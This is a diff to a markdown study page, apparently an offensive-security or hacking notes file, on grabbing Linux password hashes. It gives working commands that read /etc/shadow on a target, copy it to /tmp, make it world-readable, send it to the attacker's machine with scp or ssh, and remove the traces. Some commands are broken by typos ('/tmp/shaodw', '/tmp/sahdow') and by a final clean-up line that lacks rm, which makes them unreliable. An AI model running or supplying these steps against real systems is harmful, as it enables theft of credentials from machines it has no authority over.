@@ -4,8 +4,20 @@ This page will cover different tools and techniques that we have learned about c
 ## How to grab password hashes
 There are a few different ways that password hashes can be grabbed. The first way I will cover can only be done once user access to the target system has been gained, and that user has sudo/root privileges. Once that has be acquired the password hashes can be found in /etc/shadow. The hashes can be looked at on the system using ```sudo cat /etc/shadow```. When it comes to grabbing the hashes of the passwords from the target system to your system the process changes slightly depending on what access is available. 
 
+### Have Root Access
 If you have access to the root account and root-SSH is allowed, then simply using the command ```scp root@target_ip:/etc/shadow ./filename```. This will copy the hashes from shadow on the target system to your system in the current directory under whatever filename you give it. 
 
-If root-SSH is disabled (likely in most cases) or you do not have the password for the root account. But you do have the credentials for a user with sudo privileges. The password hashes can be grabbed using the command ```ssh user@target " sudo cat /etc/shadow" > filename```. 
+### Do Not Have Root Access
+If root-SSH is disabled (likely in most cases) or you do not have the password for the root account. But you do have the credentials for a user with sudo privileges. The password hashes can be grabbed using the command ```ssh user@target " sudo cat /etc/shadow" > filename```. If this does not work, use the method below with the same sudo user. 
 
 Another way that the hashes can be grabbed is through copying shadow to /tmp/shadow on the target system and then using /tmp/shadow as the target for copying. This would need to be done if root shh is disabled, the account for the ssh transfer is a non-root account, or file permissions would prevent direct SCP access. In this case start a ssh session to the target using the gathered sudo user credentials. Once ssh'd into the target system copy shadow to /tmp using the command ```sudo cp /etc/shadow /tmp/shaodw```. The file will be copied but due to /etc/shadow being a file owned by root the /tmp/shadow will have resctrictions to reading the file. This must be changed to copy the file off of the system. Use the command ```chmod 644 /tmp/shadow``` to make the file readable. From there you can go back to your system and use the command ```scp user@target_ip:/tmp/shadow ./filename``` to copy the file your current directory under the filename given. If using this method **DO NOT** forget to go back to the ssh session and clean up by removing the /tmp/shaodw file. This clean up can be done using the command ```sudo rm /tmp/sahdow``` if the ssh session is still open. Alternatively if you have closed the ssh session the clean can be done using the command ```ssh user@target_ip "sudo rm /tmp/shadow"```. 
+
+### How to only grab specific hashes
+If you want to grab password hashes from shadow for specific accounts that can be done using the following commands. The process will be very similar to the one shown above with slight changes to specify which hashes to grab. The commands used to do this are as follows:
+``` grep -E '^(user|user|user)' /etc/shadow > /tmp/shadow
+    chmod 644 /tmp/shaodw
+    # from attacking machine
+    scp user@target_ip:/tmp/shadow ./filename
+    # clean up
+    ssh user@target_ip "sudo /tmp/shadow"
+```
